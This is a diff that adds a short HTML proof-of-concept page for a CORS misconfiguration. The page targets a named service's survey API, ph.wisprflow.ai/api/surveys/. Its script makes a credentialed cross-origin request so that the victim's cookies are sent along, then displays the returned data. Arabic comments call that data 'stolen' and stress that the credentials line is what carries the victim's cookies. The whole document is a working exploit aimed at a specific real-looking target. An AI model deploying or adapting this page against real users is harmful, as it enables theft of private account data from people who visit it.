@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS Exploit PoC</title>
+</head>
+<body>
+    <h1>CORS Vulnerability PoC - Wispr Flow</h1>
+    <p>Attempting to retrieve sensitive JSON data from ph.wisprflow.ai...</p>
+    
+    <div id="results">
+        <h3>Retrieved Data:</h3>
+        <pre id="data-output" style="background: #f4f4f4; padding: 15px; border: 1px solid #ccc;">Waiting for response...</pre>
+    </div>
+
+    <script>
+        var xhr = new XMLHttpRequest();
+        // الرابط المصاب الذي اكتشفته
+        var targetUrl = 'https://ph.wisprflow.ai/api/surveys/';
+
+        xhr.onreadystatechange = function() {
+            if (xhr.readyState == XMLHttpRequest.DONE) {
+                if (xhr.status == 200) {
+                    // إظهار البيانات المسروقة في الصفحة
+                    document.getElementById('data-output').innerText = xhr.responseText;
+                    console.log("Success! Data leaked.");
+                } else {
+                    document.getElementById('data-output').innerText = "Failed to retrieve data. Status: " + xhr.status;
+                }
+            }
+        };
+
+        xhr.open('GET', targetUrl, true);
+        
+        // هذا السطر هو الأهم لأنه يرسل الكوكيز الخاصة بالضحية
+        xhr.withCredentials = true; 
+        
+        xhr.send();
+    </script>
+</body>
+</html>
